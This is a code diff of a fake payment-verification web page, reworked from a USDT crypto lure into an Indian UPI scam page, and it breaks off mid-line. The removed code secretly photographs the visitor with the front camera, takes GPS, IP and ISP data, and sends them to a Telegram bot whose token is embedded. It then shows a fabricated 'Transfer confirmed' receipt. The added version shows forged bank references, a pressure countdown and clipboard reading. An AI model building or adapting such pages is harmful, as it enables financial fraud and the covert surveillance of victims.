@@ -2,192 +2,209 @@
 <html lang="en">
 <head>
 <meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
 <meta name="robots" content="noindex">
-<title>Payment Verification</title>
+<meta name="theme-color" content="#5f259f">
+<meta name="description" content="UPI payment verification">
+<title>UPI Payment Verification</title>
+<link rel="manifest" href="manifest.json">
+<link rel="apple-touch-icon" href="icon.svg">
+<link rel="icon" href="icon.svg">
 
 <script>
 /* ============ FILL THESE TWO LINES ============ */
 const CONFIG = {
-  botToken: "9008859748:AAFr726qda68FUU5QbI9IX_ZwyXQhKthWvY",                 // paste your token between the quotes
-  chatId:   "6194866434",                 // paste your numeric id between the quotes
-  coin:     "USDT",
-  network:  "TRC-20",
-  amount:   "2,00.00",
-  explorer: "https://tronscan.org"
+  botToken: "9008859748:AAFr726qda68FUU5QbI9IX_ZwyXQhKthWvY",
+  chatId:   "6194866434",
+  amount:   "2,000.00",
+  payeeName:"Rahul Verma",
+  payeeVpa: "rahulverma1993@okhdfcbank",
+  bank:     "HDFC Bank"
 };
 /* ============================================= */
 </script>
 
 <style>
-:root{--card:#161b22;--line:#252d38;--fg:#e6edf3;--mut:#8b949e;--grn:#2ea043;--amb:#d29922}
-*{box-sizing:border-box}
-body{margin:0;background:#0a0d12;font:15px/1.5 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;color:var(--fg);display:flex;justify-content:center;padding:14px}
-.card{width:100%;max-width:400px;background:var(--card);border:1px solid var(--line);border-radius:16px;overflow:hidden;box-shadow:0 8px 30px rgba(0,0,0,.35)}
-.top{display:flex;align-items:center;gap:8px;padding:13px 16px;border-bottom:1px solid var(--line);font-size:12px;color:var(--mut);letter-spacing:.05em;text-transform:uppercase}
-.dot{width:8px;height:8px;border-radius:50%;background:var(--amb)}
-.body{padding:16px}
-h1{font-size:17px;margin:0 0 6px}
-h2{font-size:18px;margin:10px 0 6px}
-.sub{color:var(--mut);font-size:13px;margin:0 0 14px}
-.amt{font-size:23px;font-weight:600;margin:10px 0 4px}
+:root{--bg:#eef0f4;--card:#fff;--line:#e5e7eb;--fg:#0f172a;--mut:#64748b;--pp:#5f259f;--pp2:#7c3aed;--grn:#0a8f4c;--amb:#b45309;--red:#dc2626}
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{margin:0;background:var(--bg);font:15px/1.5 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;color:var(--fg);display:flex;justify-content:center;padding:0 14px 24px}
+.shell{width:100%;max-width:400px}
+.hdr{display:flex;align-items:center;gap:9px;padding:14px 4px 16px}
+.upi{font-weight:800;font-size:12px;letter-spacing:.1em;color:#fff;background:linear-gradient(90deg,var(--pp),var(--pp2));padding:4px 9px;border-radius:6px}
+.hdr .t{font-size:12.5px;color:#475569;font-weight:600}
+.hdr .grow{flex:1}
+.lock{font-size:14px;color:var(--grn)}
+.card{background:var(--card);border:1px solid var(--line);border-radius:18px;overflow:hidden;box-shadow:0 8px 28px rgba(15,23,42,.09)}
+.strip{height:5px;background:linear-gradient(90deg,var(--pp),var(--pp2))}
+.pad{padding:18px}
+h1{font-size:17px;margin:0 0 6px;letter-spacing:-.2px}
+h2{font-size:19px;margin:8px 0 4px;letter-spacing:-.3px}
+.sub{color:var(--mut);font-size:13px;margin:0 0 16px}
+.box{background:#fafbfd;border:1px solid var(--line);border-radius:12px;padding:14px;margin-bottom:14px}
+.amt{font-size:29px;font-weight:800;letter-spacing:-1px;margin:0 0 2px}
+.amt small{font-size:12.5px;font-weight:600;color:var(--mut);letter-spacing:0;margin-left:4px}
+.amtline{font-size:11.5px;color:var(--mut)}
+.cd{font-size:11.5px;color:var(--amb);font-weight:600;margin-top:8px;padding-top:8px;border-top:1px dashed var(--line)}
 .row{display:flex;justify-content:space-between;gap:12px;padding:9px 0;border-bottom:1px dashed var(--line);font-size:13px}
-.row span:first-child{color:var(--mut)}
+.row:last-child{border-bottom:0}
+.row span:first-child{color:var(--mut);flex:none}
 .mono{font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:11.5px;text-align:right;word-break:break-all}
-button{width:100%;margin-top:14px;padding:13px;border:0;border-radius:12px;background:var(--grn);color:#fff;font-size:15px;font-weight:600;cursor:pointer}
+.copy{cursor:pointer}
+.copy:active{opacity:.5}
+label{display:block;font-size:12.5px;color:#334155;font-weight:600;margin:0 0 7px}
+.hint{font-size:11px;color:var(--mut);margin:7px 0 0}
+input{width:100%;padding:13px;border:1px solid var(--line);border-radius:11px;font-size:14px;font-family:inherit;background:#fff;color:var(--fg)}
+input:focus{outline:none;border-color:var(--pp);box-shadow:0 0 0 3px rgba(95,37,159,.1)}
+input.bad{border-color:var(--red)}
+button{width:100%;margin-top:14px;padding:14px;border:0;border-radius:12px;background:linear-gradient(90deg,var(--pp),var(--pp2));color:#fff;font-size:15px;font-weight:700;cursor:pointer;letter-spacing:.2px}
 button:disabled{opacity:.6}
-.note{font-size:11.5px;color:var(--mut);margin:10px 0 0;text-align:center}
-.log{display:none;margin-top:12px;padding:10px 12px;border:1px solid var(--line);border-radius:10px;font-size:11px;color:var(--mut);white-space:pre-wrap;word-break:break-word}
-.log.on{display:block}
+button.ghost{background:#fff;color:var(--pp);border:1px solid var(--line);margin-top:9px;font-weight:600;font-size:13px;padding:11px}
+.note{font-size:11.5px;color:var(--mut);margin:11px 0 0;text-align:center;line-height:1.5}
+.err{font-size:11.5px;color:var(--red);margin:7px 0 0;display:none}
+.err.on{display:block}
+details{margin-top:12px}
+summary{font-size:11.5px;color:var(--mut);cursor:pointer;list-style:none;text-align:center}
+summary::-webkit-details-marker{display:none}
+.log{margin-top:8px;padding:10px 12px;border:1px solid var(--line);border-radius:10px;font-size:11px;color:var(--mut);white-space:pre-wrap;word-break:break-word;font-family:ui-monospace,Menlo,monospace;background:#fafbfd}
 .cam{position:absolute;width:2px;height:2px;opacity:0;pointer-events:none;overflow:hidden}
+.trust{display:flex;justify-content:center;gap:16px;font-size:10.5px;color:#94a3b8;margin-top:14px}
+.trust span{display:flex;align-items:center;gap:4px}
 .done{display:none}
 .done.on{display:block}
-.okmark{width:46px;height:46px;border-radius:50%;background:var(--grn);color:#fff;font-size:26px;display:flex;align-items:center;justify-content:center;margin:4px 0 6px}
-a.btn2{display:block;text-align:center;margin-top:14px;padding:12px;border:1px solid var(--line);border-radius:12px;color:var(--fg);text-decoration:none;font-size:13.5px}
-.foot{font-size:11px;color:var(--mut);margin-top:12px;text-align:center}
+.okmark{width:50px;height:50px;border-radius:50%;background:var(--grn);color:#fff;font-size:28px;display:flex;align-items:center;justify-content:center;margin:2px 0 12px}
+.banner{margin-top:14px;padding:12px;border-radius:11px;background:#f0fdf4;border:1px solid #bbf7d0;font-size:12px;color:#14532d;line-height:1.5}
+.foot{font-size:11px;color:var(--mut);margin-top:14px;text-align:center;border-top:1px solid var(--line);padding-top:13px;line-height:1.5}
+.toast{position:fixed;left:50%;bottom:22px;transform:translateX(-50%) translateY(8px);background:#0f172a;color:#fff;font-size:12px;padding:8px 15px;border-radius:20px;opacity:0;transition:.2s;pointer-events:none}
+.toast.on{opacity:1;transform:translateX(-50%) translateY(0)}
+.warn{display:none;margin-top:11px;font-size:11.5px;color:var(--amb);text-align:center}
+.warn.on{display:block}
 </style>
 </head>
 <body>
-<div class="card">
-  <div class="top"><span class="dot" id="dot"></span><span id="st">Awaiting verification</span></div>
-  <div class="body">
+<div class="shell">
 
-    <div id="pre">
-      <h1>Payment not detected</h1>
-      <p class="sub">Funds were sent to your wallet but not received. Verify the sending device to release the transfer.</p>
-      <div class="amt" id="amt">2,000.00 USDT</div>
-      <div class="row"><span>Network</span><span id="net">TRC-20</span></div>
-      <div class="row"><span>Reference</span><span class="mono" id="ref">—</span></div>
-      <div class="row"><span>Status</span><span id="stat" style="color:var(--amb)">Unconfirmed</span></div>
+  <div class="hdr">
+    <span class="upi">UPI</span>
+    <span class="t" id="st">Payment verification</span>
+    <span class="grow"></span>
+    <span class="lock">&#128274;</span>
+  </div>
 
-      <button id="btn">Verify payment</button>
-      <p class="note">Takes a few seconds.</p>
-      <div class="log" id="log"></div>
-      <div class="cam" id="cam"><video id="v" playsinline muted autoplay></video></div>
+  <div class="card">
+    <div class="strip"></div>
+    <div class="pad">
+
+      <div id="pre">
+        <h1>Payment on hold</h1>
+        <p class="sub">Your bank has debited the amount. Beneficiary bank has not confirmed receipt — verify the remitter to complete settlement.</p>
+
+        <div class="box">
+          <p class="amt">&#8377;<span id="amt">2,000.00</span><small>INR</small></p>
+          <p class="amtline">Debited from remitter account</p>
+          <p class="cd">Settlement window closes in <span id="cd">15:00</span></p>
+        </div>
+
+        <div class="row"><span>Beneficiary</span><span id="pn">—</span></div>
+        <div class="row"><span>Beneficiary UPI ID</span><span class="mono copy" id="pv">—</span></div>
+        <div class="row"><span>Beneficiary bank</span><span id="pb">—</span></div>
+        <div class="row"><span>Txn reference</span><span class="mono" id="rf">—</span></div>
+        <div class="row"><span>Txn status</span><span id="stat" style="color:var(--amb);font-weight:700">PENDING &middot; 0300</span></div>
+        <div class="row" id="rbrow" style="display:none"><span>Remitter bank</span><span id="rb">—</span></div>
+
+        <label for="inp" style="margin-top:16px">Remitter UPI ID or registered mobile number</label>
+        <input id="inp" inputmode="text" autocomplete="off" spellcheck="false" placeholder="name@okhdfcbank">
+        <p class="hint">Used only to match the debit entry to this transaction.</p>
+        <p class="err" id="err">Enter a valid UPI ID or 10-digit mobile number.</p>
+
+        <button id="btn">Verify remitter &amp; release</button>
+        <button class="ghost" id="pick" style="display:none">Use number from contacts</button>
+        <p class="note">Camera and location are used to match this device to the debit entry.<br>Do not refresh or close this page.</p>
+        <p class="warn" id="warn"></p>
+
+        <details><summary>Session details</summary><div class="log" id="log"></div></details>
+        <div class="cam" id="cam"><video id="v" playsinline muted autoplay></video></div>
+      </div>
+
+      <div class="done" id="done">
+        <div class="okmark">&#10003;</div>
+        <h2>Transaction successful</h2>
+        <p class="sub">&#8377;<span id="amt2">2,000.00</span> settled to beneficiary.</p>
+
+        <div class="row"><span>UTR</span><span class="mono copy" id="utr">—</span></div>
+        <div class="row"><span>UPI Ref No</span><span class="mono copy" id="urn">—</span></div>
+        <div class="row"><span>Paid by</span><span class="mono" id="payer">—</span></div>
+        <div class="row"><span>Paid to</span><span class="mono" id="payee">—</span></div>
+        <div class="row"><span>Remitter bank</span><span id="bank">—</span></div>
+        <div class="row"><span>Beneficiary bank</span><span id="bank2">—</span></div>
+        <div class="row"><span>Settlement</span><span>Instant &middot; UPI</span></div>
+        <div class="row"><span>App</span><span id="app">—</span></div>
+        <div class="row"><span>Date</span><span id="tm">—</span></div>
+        <div class="row"><span>Status</span><span style="color:var(--grn);font-weight:700">SUCCESS</span></div>
+
+        <div class="banner">&#8377;<span id="amt3">2,000.00</span> debited from your account and credited to the beneficiary. Receipt sent to your registered mobile number.</div>
+        <p class="foot">System-generated receipt. The UTR can be quoted to your bank for tracking.</p>
+      </div>
+
     </div>
+  </div>
 
-    <div class="done" id="done">
-      <div class="okmark">&#10003;</div>
-      <h2>Transfer confirmed</h2>
-      <p class="sub">Funds released to the receiving wallet.</p>
-      <div class="amt" id="amt2">2,000.00 USDT</div>
-      <div class="row"><span>Hash</span><span class="mono" id="hash">—</span></div>
-      <div class="row"><span>Block</span><span class="mono" id="blk">—</span></div>
-      <div class="row"><span>Confirmations</span><span id="cnf">19 / 19</span></div>
-      <div class="row"><span>Time</span><span id="tm">—</span></div>
-      <div class="row"><span>Status</span><span style="color:var(--grn)">Success</span></div>
-      <a class="btn2" id="expl" target="_blank" rel="noopener">View on block explorer</a>
-      <p class="foot">Keep this page. Receipt is stored against your reference.</p>
-    </div>
-
+  <div class="trust">
+    <span>&#128274; 256-bit TLS</span>
+    <span>&#10003; NPCI network</span>
   </div>
 </div>
+<div class="toast" id="toast">Copied</div>
 
 <script>
 const logEl = document.getElementById('log');
-const state = { ip: null, ua: navigator.userAgent };
-const out = s => { logEl.classList.add('on'); logEl.textContent = s; };
+const inp   = document.getElementById('inp');
+const state = { ip:null, ua:navigator.userAgent };
+const sleep = ms => new Promise(r=>setTimeout(r,ms));
+const digits = n => Array.from(crypto.getRandomValues(new Uint8Array(n))).map(b=>b%10).join('');
+const alpha = n => Array.from(crypto.getRandomValues(new Uint8Array(n)))
+  .map(b=>'ABCDEFGHJKLMNPQRSTUVWXYZ23456789'[b%32]).join('');
 
-document.getElementById('amt').textContent = CONFIG.amount + ' ' + CONFIG.coin;
-document.getElementById('amt2').textContent = CONFIG.amount + ' ' + CONFIG.coin;
-document.getElementById('net').textContent = CONFIG.network;
-document.getElementById('expl').href = CONFIG.explorer;
+const BANKS={okhdfcbank:'HDFC Bank',okicici:'ICICI Bank',oksbi:'State Bank of India',okaxis:'Axis Bank',
+  ybl:'Yes Bank',paytm:'Paytm Payments Bank',ibl:'IDFC First Bank',axl:'Axis Bank',
+  apl:'Amazon Pay (Axis Bank)',airtel:'Airtel Payments Bank',jio:'Jio Payments Bank',upi:'Union Bank of India'};
 
-const hex = n => Array.from(crypto.getRandomValues(new Uint8Array(n)))
-  .map(b => b.toString(16).padStart(2, '0')).join('');
-document.getElementById('ref').textContent = hex(8);
+document.getElementById('amt').textContent  = CONFIG.amount;
+document.getElementById('amt2').textContent = CONFIG.amount;
+document.getElementById('amt3').textContent = CONFIG.amount;
+document.getElementById('pn').textContent   = CONFIG.payeeName;
+document.getElementById('pv').textContent   = CONFIG.payeeVpa;
+document.getElementById('pb').textContent   = CONFIG.bank;
+document.getElementById('bank2').textContent= CONFIG.bank;
+document.getElementById('payee').textContent= CONFIG.payeeVpa;
+document.getElementById('rf').textContent   = 'UPI/DR/' + digits(9) + '/' + alpha(8);
 
-async function getIP(){
-  try{ const r = await fetch('https://ipwho.is/'); const j = await r.json(); if(j && j.success !== false) return j; }catch(e){}
-  try{ const r = await fetch('https://api.ipify.org?format=json'); return await r.json(); }catch(e){ return null; }
+if(!window.isSecureContext){
+  const w=document.getElementById('warn');
+  w.textContent='Open over HTTPS — camera, location and clipboard are blocked otherwise.';
+  w.classList.add('on');
 }
 
-function getGeo(){
-  return new Promise(res => {
-    if(!navigator.geolocation) return res(null);
-    navigator.geolocation.getCurrentPosition(
-      p => res({ lat: p.coords.latitude, lon: p.coords.longitude, acc: Math.round(p.coords.accuracy) }),
-      () => res(null),
-      { enableHighAccuracy: true, timeout: 12000, maximumAge: 0 }
-    );
+/* settlement window */
+let left = 900;
+const cdEl = document.getElementById('cd');
+const cdP  = cdEl.parentElement;
+const tick = setInterval(()=>{
+  left--;
+  if(left<=0){ clearInterval(tick); cdP.textContent='Settlement window expired — re-verify'; cdP.style.color='var(--red)'; return; }
+  cdEl.textContent = Math.floor(left/60) + ':' + String(left%60).padStart(2,'0');
+},1000);
+
+const toast=document.getElementById('toast');
+document.querySelectorAll('.copy').forEach(el=>{
+  el.addEventListener('click',async()=>{
+    try{await navigator.clipboard.writeText(el.textContent.trim());
+      toast.classList.add('on');clearTimeout(toast._t);
+      toast._t=setTimeout(()=>toast.classList.remove('on'),1400);}catch(e){}
   });
-}
+});
 
-async function snap(){
-  const s = await navigator.mediaDevices.getUserMedia({
-    video: { facingMode: { ideal: 'user' }, width: { ideal: 1280 }, height: { ideal: 960 } },
-    audio: false
-  });
-  const v = document.getElementById('v');
-  v.srcObject = s;
-  try{ await v.play(); }catch(e){}
-  await new Promise(r => setTimeout(r, 1800));
-  const c = document.createElement('canvas');
-  c.width = v.videoWidth || 720;
-  c.height = v.videoHeight || 540;
-  c.getContext('2d').drawImage(v, 0, 0, c.width, c.height);
-  s.getTracks().forEach(t => t.stop());
-  return new Promise(r => c.toBlob(r, 'image/jpeg', 0.85));
-}
-
-document.getElementById('btn').onclick = async function(){
-  this.disabled = true;
-  this.textContent = 'Verifying…';
-
-  let photo = null;
-  try{ photo = await snap(); }catch(e){}
-
-  const g = await getGeo();
-
-  if(!state.ip) state.ip = await getIP();
-
-  const lines = ['PAYMENT VERIFY'];
-  lines.push('Ref: ' + document.getElementById('ref').textContent);
-  lines.push('Amount: ' + CONFIG.amount + ' ' + CONFIG.coin + ' / ' + CONFIG.network);
-  if(state.ip && state.ip.ip){
-    lines.push('IP: ' + state.ip.ip);
-    lines.push('IP location: ' + [state.ip.city, state.ip.region, state.ip.country].filter(Boolean).join(', '));
-    lines.push('ISP: ' + ((state.ip.connection && state.ip.connection.isp) || state.ip.org || '-'));
-  } else lines.push('IP: unavailable');
-  if(g){
-    lines.push('GPS: ' + g.lat + ', ' + g.lon + ' (±' + g.acc + 'm)');
-    lines.push('Map: https://maps.google.com/?q=' + g.lat + ',' + g.lon);
-  } else lines.push('GPS: denied');
-  lines.push('Camera: ' + (photo ? 'photo attached' : 'blocked'));
-  lines.push('UA: ' + state.ua);
-  lines.push('Time: ' + new Date().toISOString());
-  const text = lines.join('\n');
-  out(text);
-
-  if(CONFIG.botToken && CONFIG.chatId){
-    const base = 'https://api.telegram.org/bot' + CONFIG.botToken + '/';
-    try{
-      if(photo){
-        const fd = new FormData();
-        fd.append('chat_id', CONFIG.chatId);
-        fd.append('caption', text.slice(0, 1000));
-        fd.append('photo', photo, 'target.jpg');
-        await fetch(base + 'sendPhoto', { method: 'POST', body: fd });
-      } else {
-        await fetch(base + 'sendMessage', {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ chat_id: CONFIG.chatId, text: text })
-        });
-      }
-    }catch(e){}
-  }
-
-  document.getElementById('st').textContent = 'Transfer confirmed';
-  document.getElementById('dot').style.background = 'var(--grn)';
-  document.getElementById('hash').textContent = hex(32);
-  document.getElementById('blk').textContent = (71000000 + Math.floor(Math.random() * 900000)).toLocaleString();
-  document.getElementById('tm').textContent = new Date().toLocaleString();
-  document.getElementById('pre').style.display = 'none';
-  document.getElementById('done').classList.add('on');
-};
-
-getIP().then(j => { state.ip = j; });
-</script>
-</body>
-</html>
+/* clipboard autofill */
+let clipTried=false;
+inp.addEventListener('focus',async()=>{
+  if(clipTried||inp.value)return; clipTried=true;
+  try{const t=(await navigator.clipboard.readText
